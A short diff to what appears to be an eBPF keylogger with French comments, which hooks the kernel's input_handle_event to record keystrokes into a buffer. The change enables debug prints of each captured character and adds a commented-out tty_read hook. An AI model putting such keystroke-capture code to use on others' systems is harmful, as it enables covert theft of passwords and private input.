@@ -57,7 +57,7 @@ void init_buffer(struct msg_buffer *msg_buf) {
 // Fonction pour ajouter un caractère dans le tampon circulaire
 void add_to_buffer(struct msg_buffer *msg_buf, char key) {
     
-    //bpf_printk("Key event captured: char=%c\n", key);
+    bpf_printk("Key event captured: char=%c\n", key);
     if (msg_buf->head < MAX_MSG_SIZE) {
         msg_buf->msg[msg_buf->head] = key;
         msg_buf->head = (msg_buf->head + 1) % MAX_MSG_SIZE;
@@ -125,7 +125,7 @@ static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buff
     // Si Capslock ou Shift est activé, on convertit la lettre en majuscule
     int is_uppercase = (*capslock || *shift);
     
-    //bpf_printk("Key event captured: key=%d\n", key);
+    bpf_printk("Key event captured: key=%d\n", key);
     switch (key) {
         // Gestion des caractères alphabétiques (majuscule ou minuscule)
         case KEY_A ... KEY_Z:
@@ -208,6 +208,7 @@ static __always_inline int process_keypress(struct pt_regs *ctx, u32 pid, unsign
 
 
 SEC("kprobe/input_handle_event")
+//SEC("kprobe/tty_read")
 int wait_for_key_event(struct pt_regs *ctx) {
 
     //bpf_printk("Key event detected\n");
